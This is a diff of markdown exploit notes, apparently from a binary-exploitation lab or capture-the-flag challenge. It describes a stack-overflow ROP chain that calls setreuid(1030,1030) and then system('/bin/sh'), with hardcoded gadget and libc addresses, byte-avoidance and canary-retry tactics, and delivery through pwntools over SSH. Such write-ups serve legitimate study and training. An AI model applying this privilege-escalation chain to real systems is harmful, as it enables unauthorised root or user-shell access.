@@ -71,9 +71,9 @@ struct conn {               // global conns[8], stride 0x38
 
 **ROP** (`main` has no `setreuid` → escalate directly):
 ```
-[ret] (alignment, ALIGNS=[1,0,2] auto)  ;  setreuid(1030,1030)  ;  pop rdi; &"/bin/sh"  ;  system
+setreuid(1030,1030)  ;  pop rdi; &"/bin/sh"  ;  system      (0 alignment rets here)
 ```
-`gets` → exclude `0x0a` (gadgets/addresses); if the canary contains `0x0a`, rerun. `setreuid`/`system` via `nm -D`, gadgets via executable-segment search.
+`gets` → every byte stays `0x0a`-free; if the random canary contains `0x0a`, that single-shot run fails → `run_all.sh` retries. Addresses **hardcoded** (ASLR off): `pop rdi`=`0x7ffff7d0f84b`, `pop rsi`=`0x7ffff7d10b3d`, `setreuid`=`0x7ffff7d27330`, `system`=`0x7ffff7c58750`, `/bin/sh`=`0x7ffff7dcc42f`. Delivery: pwntools + SSH, `recvuntil` on `Command:`/`Data for conn`. Alignment is hardcoded 0 (add a `ret` only if `system` segfaults).
 
 ---
 
